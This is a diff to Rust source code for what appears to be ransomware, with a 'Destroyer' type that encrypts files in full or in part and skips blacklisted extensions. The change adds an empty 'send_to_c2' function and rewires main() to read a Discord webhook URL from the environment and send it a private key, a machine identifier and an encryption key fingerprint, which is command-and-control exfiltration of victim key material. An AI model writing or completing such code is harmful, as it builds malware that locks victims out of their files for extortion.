@@ -9,7 +9,6 @@ use std::{path::PathBuf};
 use fluxencrypt::{Config, HybridCipher, env};
 use fluxencrypt::keys::{KeyPair, private_key, public_key};
 
-
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum EncryptionMode {
     Full, // Encrypt the entire file.
@@ -29,17 +28,27 @@ impl Destroyer {
             black_list_extensions: pkg::black_list(),
         })
     }
+
+    fn send_to_c2() {
+        
+    }
 }
 
 #[tokio::main]
 async fn main() -> Result<(), String> {
     dotenvy::dotenv().ok();
+    let url = std::env::var("DISCORD_WEBHOOK").map_err(|_| "DISCORD_WEBHOOK not set in .env".to_string())?;
 
-    let webhook = DiscordWebhook::new("private_key".to_string(), "machine_identifier".to_string(), "encryption_key_fingerprint".to_string()).unwrap();
+    let webhook = DiscordWebhook::new(
+        url,
+        "private_key".to_string(),
+        "machine_identifier".to_string(),
+        "encryption_key_fingerprint".to_string()
+    ).unwrap();
+
     webhook.send().unwrap();
-
     drop(webhook);
-    
+
     tokio::time::sleep(
         std::time::Duration::from_secs(5)
     ).await;
